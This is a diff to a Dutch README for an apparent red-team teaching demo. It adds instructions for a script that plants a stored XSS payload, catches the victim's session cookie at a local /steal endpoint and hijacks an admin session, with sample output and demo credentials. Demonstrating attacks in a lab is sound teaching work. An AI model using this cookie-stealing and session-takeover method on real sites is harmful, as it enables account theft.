@@ -68,7 +68,39 @@ slachtoffer, vangt de cookie op en bewijst de overname. Voorbeeld:
 
 ---
 
-## Live demo met een echte browser (voor de video)
+## Live demo — script wacht op een echte login (aanbevolen voor de video)
+
+`live_capture.py` plant de payload, start de catcher en **wacht** tot een echt
+slachtoffer inlogt en /notes opent. Zodra de cookie binnenkomt, neemt de
+aanvaller de sessie automatisch over.
+
+```bash
+cd red-team/tools
+python live_capture.py --url http://localhost:8080
+```
+
+```
+[1] Catcher luistert op 0.0.0.0:9000 (payload-doel: http://localhost:9000/steal)
+[2] XSS-payload geplant via /notes
+[3] WACHTEN... Log nu in een browser in als een slachtoffer en open 'Berichten'.
+    wachten op login... (4s)
+[+] COOKIE OPGEVANGEN van 127.0.0.1
+    session = eyJ1c2VyIjoiYWRtaW4ifQ...
+    inhoud  = {'user': 'admin'}
+    [+] SESSIE OVERGENOMEN — ingelogd als 'admin' zonder wachtwoord.
+```
+
+Terwijl het script wacht: open **http://localhost:8080** in een (incognito-)venster,
+log in als bv. `admin` / `admin123`, en klik op **Berichten**. Het script vangt
+dan de cookie op en neemt de sessie over.
+
+Opties: `--catcher-host <ip>` als het slachtoffer op een andere machine zit,
+`--no-plant` als de payload er al staat, `--keep` om te blijven luisteren,
+`--timeout <sec>` voor een maximale wachttijd.
+
+---
+
+## Handmatige live demo met een echte browser
 
 1. **Start de catcher** (aanvallersserver):
    ```bash
